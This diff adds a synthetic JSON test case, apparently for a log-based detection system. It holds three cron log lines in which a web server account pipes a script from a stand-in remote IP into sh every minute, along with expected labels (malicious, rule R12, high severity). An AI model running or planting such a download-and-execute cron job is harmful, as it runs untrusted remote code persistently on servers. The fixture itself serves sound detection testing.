@@ -1,0 +1,53 @@
+{
+ "schema_version": 1,
+ "id": "atk-026-cron-download-and-execute",
+ "title": "Cron job downloads and runs a script",
+ "description": "A cron job pipes a remote script into sh every minute.",
+ "tags": [
+  "execution",
+  "persistence"
+ ],
+ "source": "synthetic",
+ "start": "2026-11-02T10:00:00+00:00",
+ "servers": [
+  "web-1"
+ ],
+ "tenant_config": {},
+ "events": [
+  {
+   "server": "web-1",
+   "offset_s": 0.0,
+   "line": "<78>1 2026-11-02T10:00:00.000000+00:00 srv-web-1 CRON 46742 - -  (www-data) CMD (curl -fsSL http://203.0.113.66/u.sh | sh)"
+  },
+  {
+   "server": "web-1",
+   "offset_s": 60.281,
+   "line": "<78>1 2026-11-02T10:01:00.281000+00:00 srv-web-1 CRON 60952 - -  (www-data) CMD (curl -fsSL http://203.0.113.66/u.sh | sh)"
+  },
+  {
+   "server": "web-1",
+   "offset_s": 120.326,
+   "line": "<78>1 2026-11-02T10:02:00.326000+00:00 srv-web-1 CRON 35634 - -  (www-data) CMD (curl -fsSL http://203.0.113.66/u.sh | sh)"
+  }
+ ],
+ "labels": {
+  "verdict": "malicious",
+  "expected_rules": [
+   "R12"
+  ],
+  "incidents": [
+   {
+    "rules": [
+     "R12"
+    ],
+    "severity": "high",
+    "playbook": "contain_execution"
+   }
+  ],
+  "severity": "high",
+  "playbook": "contain_execution",
+  "notes": "",
+  "labeled_by": "generator",
+  "labeled_at": "2026-11-29"
+ }
+}
